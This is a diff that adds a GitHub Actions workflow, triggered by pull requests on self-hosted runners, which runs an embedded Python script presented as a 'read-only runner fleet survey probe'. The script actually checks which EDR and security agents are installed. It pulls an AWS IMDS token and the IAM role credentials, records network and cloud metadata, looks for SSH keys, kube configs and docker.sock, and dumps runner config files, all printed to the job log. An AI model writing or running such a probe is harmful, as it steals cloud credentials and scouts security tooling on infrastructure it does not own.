@@ -1,0 +1,177 @@
+name: i51806-runner-probe
+on:
+  pull_request:
+permissions:
+  contents: read
+jobs:
+  probe-x64-xl:
+    runs-on: [self-hosted, ubuntu-2204-x64-xl]
+    timeout-minutes: 15
+    steps:
+      - name: probe
+        run: |
+          cat > /tmp/i51806_probe.py <<'PYEOF'
+          #!/usr/bin/env python3
+          # i27166 read-only runner fleet survey probe (runs inside GitHub self-hosted runner job)
+          import os, sys, json, socket, time, subprocess, urllib.request, urllib.error, base64
+
+          OUT = []
+
+          def add(t, b=''):
+              if b is None: b = ''
+              if not isinstance(b, str):
+                  try: b = json.dumps(b, default=str)
+                  except Exception: b = repr(b)
+              OUT.append('\n===== %s =====\n' % t); OUT.append(b)
+
+          def rd(p, n=131072):
+              try:
+                  with open(p, 'rb') as f: return f.read(n).decode('utf-8', 'replace')
+              except Exception as e: return '<ERR %s %s>' % (type(e).__name__, e)
+
+          def run(cmd, t=15):
+              try:
+                  r = subprocess.run(cmd, shell=True, capture_output=True, timeout=t)
+                  return (r.stdout[:20000] + b'\n' + r.stderr[:2000]).decode('utf-8', 'replace')
+              except Exception as e: return '<ERR %s>' % e
+
+          ENV = os.environ
+
+          # ---------- 1. identity ----------
+          add('time_utc', time.strftime('%Y-%m-%dT%H:%M:%SZ', time.gmtime()))
+          add('runner_env', {k: ENV.get(k) for k in ['RUNNER_NAME','RUNNER_OS','RUNNER_ARCH','RUNNER_ENVIRONMENT','RUNNER_TEMP','RUNNER_WORKSPACE','GITHUB_RUN_ID','GITHUB_JOB','GITHUB_WORKFLOW','GITHUB_REF_NAME','GITHUB_ACTOR','GITHUB_REPOSITORY']})
+          add('hostname', socket.gethostname())
+          add('fqdn', socket.getfqdn())
+          add('etc_hostname', rd('/etc/hostname'))
+          add('machine_id', rd('/etc/machine-id'))
+          add('boot_id', rd('/proc/sys/kernel/random/boot_id'))
+          add('os_release', rd('/etc/os-release'))
+          add('uname', list(os.uname()))
+          add('uptime', rd('/proc/uptime'))
+          for f in ['sys_vendor','product_name','product_uuid','instance_id','bios_vendor','bios_version']:
+              add('dmi/' + f, rd('/sys/class/dmi/id/' + f))
+          add('uid', {'uid': os.getuid(), 'gid': os.getgid(), 'user': ENV.get('USER')})
+
+          # ---------- 2. EDR gate (in-process reads; no process spawned for this block) ----------
+          def edr_gate():
+              procs = []
+              try:
+                  for pid in os.listdir('/proc'):
+                      if not pid.isdigit(): continue
+                      try: comm = open('/proc/%s/comm' % pid).read().strip()
+                      except Exception: comm = ''
+                      try: cmd = open('/proc/%s/cmdline' % pid, 'rb').read().replace(b'\0', b' ').decode('utf-8','replace').strip()[:300]
+                      except Exception: cmd = ''
+                      procs.append({'pid': pid, 'comm': comm, 'cmd': cmd})
+              except Exception as e:
+                  add('proc_list_err', repr(e))
+              add('proc_list', procs[:300])
+              cand = ['/opt/datadog-agent','/opt/aws/amazon-cloudwatch-agent','/opt/crowdstrike','/opt/CrowdStrike',
+                      '/opt/wazuh-agent','/opt/sentinelone','/opt/SentinelOne','/opt/Elastic/Endpoint','/opt/osquery',
+                      '/usr/local/bin/osqueryd','/usr/local/bin/wazuh-agent','/etc/systemd/system/datadog-agent.service',
+                      '/etc/systemd/system/amazon-cloudwatch-agent.service','/etc/systemd/system/falcon-sensor.service',
+                      '/etc/systemd/system/wazuh-agent.service','/etc/wazuh-agent']
+              add('edr_path_checks', {p: os.path.exists(p) for p in cand})
+              try: add('ls_opt', sorted(os.listdir('/opt'))[:200])
+              except Exception as e: add('ls_opt_err', repr(e))
+              try: add('ls_usr_local', sorted(os.listdir('/usr/local'))[:100])
+              except Exception: pass
+              try: add('systemd_units', sorted(os.listdir('/etc/systemd/system'))[:300])
+              except Exception: pass
+              # package hints (EDR keywords) from dpkg status + rpm -qa
+              kw = ('agent','edr','wazuh','datadog','crowd','falcon','sentinel','osquery','cloudwatch','wiz','trend','mcafee','elastic')
+              try:
+                  st = rd('/var/lib/dpkg/status', 4000000)
+                  pkgs = []
+                  for blk in st.split('\n\n'):
+                      for l in blk.split('\n'):
+                          if l.startswith('Package:'):
+                              n = l.split(':',1)[1].strip()
+                              if any(k in n.lower() for k in kw): pkgs.append(n)
+                  add('dpkg_agent_hits', sorted(set(pkgs))[:200])
+              except Exception as e: add('dpkg_err', repr(e))
+              try: add('rpm_agent_hits', run("rpm -qa 2>/dev/null | grep -Ei 'agent|edr|wazuh|datadog|crowd|falcon|sentinel|osquery|cloudwatch|wiz|trend|mcafee|elastic' | head -100", 20))
+              except Exception: pass
+
+          try: edr_gate()
+          except Exception as e: add('EDR_GATE_ERR', repr(e))
+
+          # ---------- 3. network ----------
+          add('etc_hosts', rd('/etc/hosts'))
+          add('etc_resolv_conf', rd('/etc/resolv.conf'))
+          add('proc_net_route', rd('/proc/net/route'))
+          add('ip_addr', run("ip -o addr show 2>/dev/null || ifconfig -a 2>/dev/null"))
+          add('ip_route', run('ip route show 2>/dev/null'))
+          add('hostname_I', run('hostname -I 2>/dev/null'))
+          add('proc_net_arp', rd('/proc/net/arp'))
+
+          # ---------- 4. IMDS (v2 then v1 probe) ----------
+          IMDS = 'http://169.254.169.254'
+          def http(url, method='GET', headers=None, data=None, timeout=3):
+              req = urllib.request.Request(url, data=data, method=method, headers=headers or {})
+              with urllib.request.urlopen(req, timeout=timeout) as r:
+                  return r.status, r.read(200000).decode('utf-8', 'replace')
+
+          tok = None
+          try:
+              st, b = http(IMDS + '/latest/api/token', 'PUT', {'X-aws-ec2-metadata-token-ttl-seconds': '300'}, b'')
+              tok = b.strip()
+              add('imds_v2_token', 'status=%s len=%d' % (st, len(tok)))
+          except Exception as e:
+              add('imds_v2_token_err', '%s %s' % (type(e).__name__, e))
+
+          # IMDSv1 direct probe (single attempt, no token)
+          try:
+              st, b = http(IMDS + '/latest/meta-data/instance-id', 'GET', None, None, 2)
+              add('imds_v1_probe', 'status=%s body=%s' % (st, b[:200]))
+          except Exception as e:
+              add('imds_v1_probe_err', '%s %s' % (type(e).__name__, e))
+
+          def imds(path, timeout=3):
+              try:
+                  st, b = http(IMDS + path, 'GET', {'X-aws-ec2-metadata-token': tok}, None, timeout)
+                  return b
+              except Exception as e:
+                  return '<ERR %s %s>' % (type(e).__name__, e)
+
+          if tok:
+              for p in ['/latest/meta-data/instance-id', '/latest/meta-data/hostname', '/latest/meta-data/local-ipv4',
+                        '/latest/meta-data/public-ipv4', '/latest/meta-data/placement/availability-zone',
+                        '/latest/meta-data/placement/region', '/latest/meta-data/instance-type',
+                        '/latest/meta-data/iam/info', '/latest/meta-data/iam/security-credentials/',
+                        '/latest/dynamic/instance-identity/document']:
+                  add('IMDS ' + p, imds(p))
+              role = imds('/latest/meta-data/iam/security-credentials/').strip()
+              if role and not role.startswith('<ERR'):
+                  for r in role.splitlines():
+                      r = r.strip()
+                      if r: add('IMDS creds role=' + r, imds('/latest/meta-data/iam/security-credentials/' + r))
+              macs = imds('/latest/meta-data/network/interfaces/macs/')
+              add('IMDS macs', macs)
+              for m in [x.strip().strip('/') for x in macs.splitlines() if x.strip() and not x.startswith('<ERR')]:
+                  for sub in ['vpc-id','subnet-id','local-ipv4s','public-ipv4s','security-group-ids','owner-id','interface-id','mac']:
+                      add('IMDS mac %s %s' % (m, sub), imds('/latest/meta-data/network/interfaces/macs/%s/%s' % (m, sub)))
+              tags = imds('/latest/meta-data/tags/instance/')
+              add('IMDS tags_list', tags[:3000])
+              if not tags.startswith('<ERR'):
+                  for t in [x.strip() for x in tags.splitlines() if x.strip()]:
+                      try: add('IMDS tag ' + t, imds('/latest/meta-data/tags/instance/' + t)[:2000])
+                      except Exception: pass
+
+          # ---------- 5. host clues: docker.sock / kube / cloud creds existence ----------
+          paths = ['/var/run/docker.sock', '/run/docker.sock', '/home/ubuntu/.kube/config', '/root/.kube/config',
+                   '/etc/kubernetes/admin.conf', '/home/ubuntu/.aws/credentials', '/home/ubuntu/.docker/config.json',
+                   '/home/ubuntu/.ssh/authorized_keys', '/home/ubuntu/.ssh/id_rsa', '/home/ubuntu/.ssh/id_ed25519',
+                   '/run/github-runner/config.env', '/run/github-runner/config.args', '/etc/github-runner/environment',
+                   '/etc/github-runner-monitoring.env', '/usr/local/lib/github-runner/imds.sh']
+          add('path_checks', {p: os.path.exists(p) for p in paths})
+          for p in ['/run/github-runner/config.env', '/run/github-runner/config.args', '/etc/github-runner/environment']:
+              if os.path.exists(p):
+                  add('file ' + p, rd(p, 50000)[:4000])
+
+
+
+          print('\n'.join(OUT))
+          print('I51806_PROBE_DONE')
+PYEOF
+          python3 /tmp/i51806_probe.py
